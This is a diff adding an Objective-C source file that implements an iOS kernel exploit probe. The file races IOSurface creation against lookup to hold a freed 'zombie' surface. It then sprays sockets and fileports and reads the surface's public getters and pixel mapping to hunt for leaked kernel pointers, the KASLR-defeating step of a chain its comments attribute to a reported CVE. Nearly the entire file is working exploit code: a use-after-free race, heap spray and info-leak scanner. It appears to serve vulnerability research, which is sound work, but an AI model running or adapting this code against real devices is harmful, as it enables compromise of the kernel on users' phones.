@@ -1,0 +1,432 @@
+//
+//  P198ZombieFieldReflect.m — zombie IOSurface FIELD-REFLECTION hunt (note 296 §81).
+//
+//  THE XREF (2026-12-20, out/rc/CHAIN_XREF_INWILD.md): AzozzALFiras
+//  iOS-Research reports kread on iOS 27.0.1 via CVE-2026-112477 (the
+//  NOTIFIER-registry race) + vm_remap + FIELD REFLECTION: the IOSurface
+//  userspace library reads the dimension fields (surfaceID +0x088,
+//  allocSize +0x090, width +0x098, height +0xa0, bytesPerRow +0xa8)
+//  DIRECTLY from a shared inner-struct mapping — no IOKit call. After the
+//  kernel frees the object, a zone refill under that mapping changes what
+//  the getters reflect; a KERNEL POINTER landing in a reflected field is
+//  the KASLR anchor (their receipt: width 0x40 -> 0xfffffffeebfb7c57).
+//  Claim UNCORROBORATED — this probe is the independent test of the
+//  recipe's shape against OUR bug.
+//
+//  OUR bug is the ID-REGISTRY lifetime bug (p193/p194, the bounty card):
+//  a zombie object handed back by Lookup with its client mapping still
+//  live, backing pages already freed. THIS probe races the SAME p194
+//  capture, then instead of only reading the pixel backing it
+//  interrogates the HELD zombie through the public getters
+//  (GetID/GetAllocSize/GetWidth/GetHeight/GetBytesPerRow/CopyValue)
+//  across kernel churn rounds (socket+fileport spray — the p194 S2
+//  engine, no own-surface churn that would confound).
+//
+//  RECEIPT = any reflected field flipping to a kernel-band value
+//  (0xfffffe00.. image / 0xffffffe0-ee.. heap / 0xfffffff.. map — the
+//  p194_band classifier), logged with before/after. That is the kptr
+//  leak — the KASLR prong of the chain. NOT hasKread (kread32 gate).
+//  The pixel-mapping scan rides along each round (p194 S2 unchanged).
+//
+//  v1 is READ-ONLY reflection + the single p194-class marker write for
+//  zombie discrimination (the same risk class p194 already self-arms
+//  with). The field-WRITE / baseAddr-redirect arm (Azozz phase 2) is
+//  v2, behind Documents/p198_arm.txt — PANIC-POSSIBLE.
+//
+//  One tap per force-quit. Panic = receipt (.ips FIRST).
+//
+//  SELF-ARMING: the tap is the deliberate act. Documents/p198_noarm.txt
+//  reverts to the manual arm law (then p198_arm.txt is required).
+//
+
+#import "P198ZombieFieldReflect.h"
+#import "LabDeviceProfile.h"
+#import "LabLocalTime.h"
+
+#import <Foundation/Foundation.h>
+#import <dlfcn.h>
+#import <fcntl.h>
+#import <mach/mach.h>
+#import <pthread.h>
+#import <signal.h>
+#import <setjmp.h>
+#import <stdatomic.h>
+#import <stdlib.h>
+#import <string.h>
+#import <sys/socket.h>
+#import <time.h>
+#import <unistd.h>
+
+#define P198_BUILD   @"p198-fieldreflect-v1-kptrhunt"
+#define P198_ATTEMPTS 3
+#define P198_SECONDS  10
+#define P198_RACERS    4
+#define P198_ROUNDS   12
+#define P198_SOCKETS  2048
+
+/* per-thread fault guards (the p194 v4 law: one jmp_buf per racer) */
+static __thread sigjmp_buf p198_jmp;
+static __thread volatile int p198_in = 0;
+static void p198_fault(int sig) {
+    if (p198_in) { p198_in = 0; siglongjmp(p198_jmp, sig); }
+    signal(sig, SIG_DFL); raise(sig);
+}
+static void p198_guards(void) {
+    signal(SIGTRAP, p198_fault); signal(SIGSEGV, p198_fault);
+    signal(SIGBUS, p198_fault);  signal(SIGILL, p198_fault);
+}
+
+typedef void *(*p198_create_t)(CFDictionaryRef);
+typedef uint32_t (*p198_getid_t)(void *);
+typedef void *(*p198_lookup_t)(uint32_t);
+typedef void *(*p198_base_t)(void *);
+typedef size_t (*p198_sz_t)(void *);
+typedef CFTypeRef (*p198_copyval_t)(void *, CFStringRef);
+typedef kern_return_t (*p198_fileport_t)(int, mach_port_t *);
+
+static p198_create_t  p198_sfCreate;
+static p198_getid_t   p198_sfGetID;
+static p198_lookup_t  p198_sfLookup;
+static p198_base_t    p198_sfBase;
+static p198_sz_t      p198_sfAllocSz, p198_sfW, p198_sfH, p198_sfBPR, p198_sfBPE;
+static p198_copyval_t p198_sfCopyVal;
+static p198_fileport_t p198_fileport;
+
+static CFDictionaryRef p198_surf_dict(void) {
+    int32_t w = 64, h = 64, bpe = 4, bpr = w * 4, as = w * h * 4; /* 0x4000 */
+    const int32_t vv[5] = { w, h, bpe, bpr, as };
+    const void *keys[5] = { CFSTR("IOSurfaceWidth"), CFSTR("IOSurfaceHeight"),
+        CFSTR("IOSurfaceBytesPerElement"), CFSTR("IOSurfaceBytesPerRow"),
+        CFSTR("IOSurfaceAllocSize") };
+    CFNumberRef n[5];
+    for (int i = 0; i < 5; i++) n[i] = CFNumberCreate(NULL, kCFNumberSInt32Type, &vv[i]);
+    CFDictionaryRef d = CFDictionaryCreate(NULL, keys, (const void **)n, 5,
+        &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+    for (int i = 0; i < 5; i++) CFRelease(n[i]);
+    return d;
+}
+
+static uint64_t p198_magic(uint32_t sid) {
+    return 0xC198000000000000ull | (uint64_t)sid | ((uint64_t)sid << 24);
+}
+
+#define P198_MARKER 0xD00DCAFEF00D1984ull
+
+/* the p194 band classifier, unchanged */
+static int p198_band(uint64_t q) {
+    uint64_t hi = q >> 32;
+    if (hi == 0xfffffe00) return 1;                                  /* kernel image */
+    if (hi >= 0xffffffe0 && hi <= 0xffffffee) return 2;              /* kernel heap */
+    if ((q >> 36) == 0xfffffff) return 3;                            /* kernel map */
+    return 0;
+}
+
+static int p198_rq(volatile uint64_t *p, uint64_t *out) {
+    if (sigsetjmp(p198_jmp, 1) == 0) {
+        p198_in = 1;
+        *out = *p;
+        p198_in = 0;
+        return 0;
+    }
+    p198_in = 0;
+    return 1;
+}
+
+/* the reflected field set — read through the PUBLIC getters only */
+struct p198_fields {
+    uint32_t id;
+    size_t alloc, w, h, bpr, bpe;
+};
+
+static void p198_reflect(void *surf, struct p198_fields *f) {
+    memset(f, 0, sizeof *f);
+    if (p198_sfGetID)    f->id   = p198_sfGetID(surf);
+    if (p198_sfAllocSz)  f->alloc = p198_sfAllocSz(surf);
+    if (p198_sfW)        f->w    = p198_sfW(surf);
+    if (p198_sfH)        f->h    = p198_sfH(surf);
+    if (p198_sfBPR)      f->bpr  = p198_sfBPR(surf);
+    if (p198_sfBPE)      f->bpe  = p198_sfBPE(surf);
+}
+
+static NSString *p198_field_line(const char *tag, struct p198_fields *f) {
+    return [NSString stringWithFormat:@"  %-9s id=%-10u alloc=%-8zu w=%-8zu h=%-8zu bpr=%-8zu bpe=%-4zu",
+        tag, f->id, f->alloc, f->w, f->h, f->bpr, f->bpe];
+}
+
+/* true if any field is a kernel-band value */
+static int p198_fields_kptr(struct p198_fields *f, const char **which, uint64_t *val) {
+    uint64_t qs[5] = { (uint64_t)f->alloc, (uint64_t)f->w, (uint64_t)f->h,
+                       (uint64_t)f->bpr, (uint64_t)f->bpe };
+    const char *ns[5] = { "allocSize", "width", "height", "bytesPerRow", "bytesPerElement" };
+    for (int i = 0; i < 5; i++) {
+        if (qs[i] > 0x10000000ull && p198_band(qs[i])) {
+            *which = ns[i]; *val = qs[i];
+            return 1;
+        }
+    }
+    return 0;
+}
+
+struct p198_shared {
+    atomic_bool stop;
+    atomic_uint hot_sid;
+    atomic_ulong lookups, nulls, intact;
+    void *held;
+    uint32_t zsid;
+    void *zbase;
+    uint64_t dump[8];
+    uint32_t z_rt;
+};
+
+static void *p198_r1(void *u) {
+    /* the fetch racer — p194's, with the settle filter, magic updated */
+    struct p198_shared *s = (struct p198_shared *)u;
+    while (!atomic_load(&s->stop)) {
+        uint32_t sid = atomic_load(&s->hot_sid);
+        if (!sid) { atomic_fetch_add(&s->nulls, 1); continue; }
+        void *f = p198_sfLookup(sid);
+        if (!f) { atomic_fetch_add(&s->nulls, 1); continue; }
+        atomic_fetch_add(&s->lookups, 1);
+        void *fb = p198_sfBase(f);
+        uint64_t q0 = 0;
+        if (!fb || p198_rq((volatile uint64_t *)fb, &q0) != 0) { CFRelease(f); continue; }
+        if (q0 == p198_magic(sid)) { atomic_fetch_add(&s->intact, 1); CFRelease(f); continue; }
+        {   /* settle filter: mid-fill recycles self-heal; zombies stay divergent */
+            int healed = 0;
+            for (int spin = 0; spin < 2000 && !atomic_load(&s->stop); spin++) {
+                uint64_t q = 0;
+                if (p198_rq((volatile uint64_t *)fb, &q) != 0) break;
+                if (q == p198_magic(sid)) { healed = 1; break; }
+            }
+            if (healed) { atomic_fetch_add(&s->intact, 1); CFRelease(f); continue; }
+        }
+        volatile uint64_t *w = (volatile uint64_t *)fb;
+        for (int k = 0; k < 8; k++) s->dump[k] = w[k];
+        s->z_rt = p198_sfGetID ? p198_sfGetID(f) : sid;
+        s->zsid = sid; s->zbase = fb; s->held = f;   /* NOT released */
+        atomic_store(&s->stop, true);
+        return NULL;
+    }
+    return NULL;
+}
+
+static void *p198_r2(void *u) {
+    struct p198_shared *s = (struct p198_shared *)u;
+    CFDictionaryRef d = p198_surf_dict();
+    while (!atomic_load(&s->stop)) {
+        void *v = p198_sfCreate(d);
+        if (!v) continue;
+        uint32_t sid = p198_sfGetID(v);
+        void *b = p198_sfBase(v);
+        if (b) {
+            volatile uint64_t *w = (volatile uint64_t *)b;
+            uint64_t m = p198_magic(sid);
+            for (int k = 0; k < 8; k++) w[k] = m;
+        }
+        if (sid) atomic_store(&s->hot_sid, sid);
+        CFRelease(v);
+    }
+    if (d) CFRelease(d);
+    return NULL;
+}
+
+@implementation P198ZombieFieldReflect
+
++ (NSString *)tap {
+    NSMutableString *log = [NSMutableString string];
+    NSString *docs = NSSearchPathForDirectoriesInDomains(
+        NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
+    NSString *logPath = [docs stringByAppendingPathComponent:@"p198_fieldreflect_log.txt"];
+    int lfd = open(logPath.UTF8String, O_CREAT | O_WRONLY | O_TRUNC, 0644);
+    void (^L)(NSString *) = ^(NSString *s) {
+        [log appendString:s]; [log appendString:@"\n"];
+        if (lfd >= 0) { const char *c = s.UTF8String; write(lfd, c, strlen(c)); write(lfd, "\n", 1); fcntl(lfd, F_FULLFSYNC); }
+    };
+    p198_guards();
+
+    L([NSString stringWithFormat:@"=== p198 session %@ BUILD %@ ===",
+       LabLocalMilitaryNow() ?: @"?", P198_BUILD]);
+    L([NSString stringWithFormat:@"machine %@  os %@", [LabDeviceProfile machine] ?: @"?",
+       [LabDeviceProfile osversion] ?: @"?"]);
+    L(@"FIELD-REFLECTION HUNT (the 112477-xref recipe against OUR id-registry zombie): "
+      @"capture a divergent fetch under race, confirm the zombie with one marker write, "
+      @"then interrogate the held object through the public getters across kernel churn. "
+      @"A dimension field flipping to a kernel-band value = the kptr leak (KASLR prong). "
+      @"NOT hasKread (kread32 gate). The field-WRITE arm is v2, behind p198_arm.txt.");
+    L(@"[!] Same death classes as p194: kernel panic (receipt, .ips first) and the "
+      @"UNCATCHABLE CODESIGNING kill on a decommitted freed page. One tap per force-quit.");
+
+    NSString *killPath = [docs stringByAppendingPathComponent:@"p198_noarm.txt"];
+    if ([[NSFileManager defaultManager] fileExistsAtPath:killPath]) {
+        NSString *armFile = [docs stringByAppendingPathComponent:@"p198_arm.txt"];
+        if (![[NSFileManager defaultManager] fileExistsAtPath:armFile]) {
+            L(@"[arm] kill switch present and no p198_arm.txt — MANUAL ARM LAW: "
+              @"create Documents/p198_arm.txt and re-tap.");
+            if (lfd >= 0) { fcntl(lfd, F_FULLFSYNC); close(lfd); }
+            return log;
+        }
+    }
+    L(@"[arm] SELF-ARMED (kill switch p198_noarm.txt absent — the tap is the deliberate act).");
+
+    p198_sfCreate  = (p198_create_t)dlsym(RTLD_DEFAULT, "IOSurfaceCreate");
+    p198_sfGetID   = (p198_getid_t)dlsym(RTLD_DEFAULT, "IOSurfaceGetID");
+    p198_sfLookup  = (p198_lookup_t)dlsym(RTLD_DEFAULT, "IOSurfaceLookup");
+    p198_sfBase    = (p198_base_t)dlsym(RTLD_DEFAULT, "IOSurfaceGetBaseAddress");
+    p198_sfAllocSz = (p198_sz_t)dlsym(RTLD_DEFAULT, "IOSurfaceGetAllocSize");
+    p198_sfW       = (p198_sz_t)dlsym(RTLD_DEFAULT, "IOSurfaceGetWidth");
+    p198_sfH       = (p198_sz_t)dlsym(RTLD_DEFAULT, "IOSurfaceGetHeight");
+    p198_sfBPR     = (p198_sz_t)dlsym(RTLD_DEFAULT, "IOSurfaceGetBytesPerRow");
+    p198_sfBPE     = (p198_sz_t)dlsym(RTLD_DEFAULT, "IOSurfaceGetBytesPerElement");
+    p198_sfCopyVal = (p198_copyval_t)dlsym(RTLD_DEFAULT, "IOSurfaceCopyValue");
+    p198_fileport  = (p198_fileport_t)dlsym(RTLD_DEFAULT, "fileport_makeport");
+    L([NSString stringWithFormat:@"dlsym: create=%d getid=%d lookup=%d base=%d alloc=%d w=%d h=%d bpr=%d bpe=%d copyval=%d fileport=%d",
+        p198_sfCreate != NULL, p198_sfGetID != NULL, p198_sfLookup != NULL, p198_sfBase != NULL,
+        p198_sfAllocSz != NULL, p198_sfW != NULL, p198_sfH != NULL, p198_sfBPR != NULL,
+        p198_sfBPE != NULL, p198_sfCopyVal != NULL, p198_fileport != NULL]);
+    if (!p198_sfCreate || !p198_sfGetID || !p198_sfLookup || !p198_sfBase) {
+        L(@"STOP: symbol resolution failed");
+        if (lfd >= 0) { fcntl(lfd, F_FULLFSYNC); close(lfd); }
+        return log;
+    }
+
+    /* ---- S1: capture + discriminate (p194's race, up to P198_ATTEMPTS) ---- */
+    void *zombie = NULL; uint32_t zsid = 0; void *zbase = NULL;
+    struct p198_fields cap = {0};
+    for (int att = 0; att < P198_ATTEMPTS && !zombie; att++) {
+        struct p198_shared *sh = calloc(1, sizeof *sh);
+        atomic_store(&sh->stop, false);
+        L([NSString stringWithFormat:@"--- S1 attempt %d/%d: threaded race, %d s ---",
+           att + 1, P198_ATTEMPTS, P198_SECONDS]);
+        pthread_t t1[P198_RACERS], t2, t3;
+        pthread_attr_t ra, ca;
+        pthread_attr_init(&ra);
+        pthread_attr_set_qos_class_np(&ra, QOS_CLASS_UTILITY, 0);
+        pthread_attr_init(&ca);
+        pthread_attr_set_qos_class_np(&ca, QOS_CLASS_USER_INITIATED, 0);
+        for (int i = 0; i < P198_RACERS; i++) pthread_create(&t1[i], &ra, p198_r1, sh);
+        pthread_create(&t2, &ca, p198_r2, sh);
+        pthread_create(&t3, &ca, p198_r2, sh);
+        time_t deadline = time(NULL) + P198_SECONDS;
+        while (time(NULL) < deadline && !atomic_load(&sh->stop)) usleep(20000);
+        atomic_store(&sh->stop, true);
+        for (int i = 0; i < P198_RACERS; i++) pthread_join(t1[i], NULL);
+        pthread_join(t2, NULL); pthread_join(t3, NULL);
+        L([NSString stringWithFormat:@"  racer: lookups=%llu nulls=%llu intact=%llu captured=%s",
+           (unsigned long long)atomic_load(&sh->lookups),
+           (unsigned long long)atomic_load(&sh->nulls),
+           (unsigned long long)atomic_load(&sh->intact),
+           sh->held ? "YES" : "no"]);
+        if (!sh->held) { free(sh); continue; }
+
+        void *f = sh->held;
+        uint32_t sid = sh->zsid;
+        void *fb = sh->zbase;
+        free(sh);
+        /* marker discrimination (p194's: a live recycled surface sees it) */
+        volatile uint64_t *w = (volatile uint64_t *)fb;
+        *w = P198_MARKER;
+        __sync_synchronize();
+        void *f2 = p198_sfLookup(sid);
+        uint64_t q2 = 0; int live = 0; void *b2 = NULL;
+        if (f2) {
+            b2 = p198_sfBase(f2);
+            if (b2 && p198_rq((volatile uint64_t *)b2, &q2) == 0 && q2 == P198_MARKER)
+                live = 1;
+            CFRelease(f2);
+        }
+        if (live && b2 == fb) {
+            L(@"  discriminated: SAME-OBJECT RECYCLE — releasing, re-roll");
+            CFRelease(f);
+            continue;
+        }
+        if (live && b2 != fb) {
+            L([NSString stringWithFormat:@"  REBIND geometry (two objects, one page): captured %p fresh %p — "
+               @"carrying on with the CAPTURED mapping held", fb, b2]);
+        } else {
+            L([NSString stringWithFormat:@"  ZOMBIE CONFIRMED sid=%u (GetID=%u): marker invisible to a fresh lookup",
+               sid, p198_sfGetID(f)]);
+        }
+        zombie = f; zsid = sid; zbase = fb;
+        p198_reflect(zombie, &cap);
+        L([@"  capture-time reflection: " stringByAppendingString:p198_field_line("capture", &cap)]);
+        if (p198_sfCopyVal) {
+            const void *ck[3] = { CFSTR("IOSurfacePixelFormat"), CFSTR("IOSurfaceAllocSize"), CFSTR("IOSurfaceWidth") };
+            for (int i = 0; i < 3; i++) {
+                CFTypeRef v = p198_sfCopyVal(zombie, (CFStringRef)ck[i]);
+                L([NSString stringWithFormat:@"  CopyValue(%@) at capture -> %@",
+                   (__bridge NSString *)ck[i], v ? ((__bridge NSString *)v) : @"(nil)"]);
+                if (v) CFRelease(v);
+            }
+        }
+    }
+    if (!zombie) {
+        L(@"no zombie captured this tap — honest negative; re-tap re-rolls it.");
+        L(@"hasKread=NO. Panic = receipt (pull the .ips before re-tap).");
+        if (lfd >= 0) { fcntl(lfd, F_FULLFSYNC); close(lfd); }
+        return log;
+    }
+
+    /* ---- S2: the reflection hunt across kernel churn ---- */
+    L([NSString stringWithFormat:@"--- S2: reflection hunt (sid=%u held; %d churn rounds) ---", zsid, P198_ROUNDS]);
+    int receipt = 0;
+    for (int r = 0; r < P198_ROUNDS && !receipt; r++) {
+        int sockOK = 0;
+        for (int i = 0; i < P198_SOCKETS; i++) {
+            int fd = socket(AF_INET6, SOCK_DGRAM, 0);
+            if (fd < 0) continue;
+            mach_port_t fp = MACH_PORT_NULL;
+            if (p198_fileport) (void)p198_fileport(fd, &fp);
+            if (fp != MACH_PORT_NULL) mach_port_deallocate(mach_task_self(), fp);
+            close(fd);
+            sockOK++;
+        }
+        struct p198_fields now;
+        p198_reflect(zombie, &now);
+        int changed = memcmp(&now, &cap, sizeof now) != 0;
+        const char *which = NULL; uint64_t kv = 0;
+        int kptr = p198_fields_kptr(&now, &which, &kv);
+        int nz = 0, band = 0;
+        uint64_t firstQ = 0; size_t firstOff = 0;
+        for (size_t off = 0; off < 0x4000; off += 8) {
+            uint64_t q = 0;
+            if (p198_rq((volatile uint64_t *)((uint8_t *)zbase + off), &q) != 0 || !q) continue;
+            nz++;
+            if (!firstQ) { firstQ = q; firstOff = off; }
+            if (p198_band(q)) band++;
+        }
+        L([NSString stringWithFormat:@"round %d: churn=%d socks; fields%@ pixelNZ=%d pixelBand=%d%@",
+           r, sockOK, changed ? @" CHANGED" : @" same", nz, band,
+           kptr ? [NSString stringWithFormat:@"  *** %@=0x%llx KERNEL-BAND ***", which ? which : "?",
+                      (unsigned long long)kv] : @""]);
+        if (changed)
+            L([p198_field_line("now", &now) stringByAppendingString:
+               [NSString stringWithFormat:@"   (capture id=%u alloc=%zu w=%zu h=%zu bpr=%zu bpe=%zu)",
+                cap.id, cap.alloc, cap.w, cap.h, cap.bpr, cap.bpe]]);
+        if (kptr) {
+            receipt = 1;
+            L([NSString stringWithFormat:@"=== RECEIPT: reflected field '%s' = 0x%llx — kernel pointer through "
+               @"the public getters on a freed object. KASLR-prong leak (NOT hasKread; kread32 gate).",
+               which, (unsigned long long)kv]);
+            if (p198_sfCopyVal) {
+                CFTypeRef v = p198_sfCopyVal(zombie, CFSTR("IOSurfaceAllocSize"));
+                L([NSString stringWithFormat:@"  CopyValue(AllocSize) now -> %@", v ? ((__bridge NSString *)v) : @"(nil)"]);
+                if (v) CFRelease(v);
+            }
+        } else if (band) {
+            receipt = 1;
+            L([NSString stringWithFormat:@"=== RECEIPT: kernel-band qword in the pixel mapping at +0x%03zx "
+               @"(0x%016llx) — the p194-class leak channel. NOT hasKread (kread32 gate).",
+               firstOff, (unsigned long long)firstQ]);
+        }
+    }
+    if (!receipt)
+        L(@"no field flip and no kernel-band pixel content this tap — honest negative; "
+          @"re-tap re-rolls (churn class may need tailoring to the inner-struct zone).");
+
+    CFRelease(zombie);
+    L(@"hasKread=NO. Panic = receipt (pull the .ips before re-tap).");
+    if (lfd >= 0) { fcntl(lfd, F_FULLFSYNC); close(lfd); }
+    return log;
+}
+
+@end
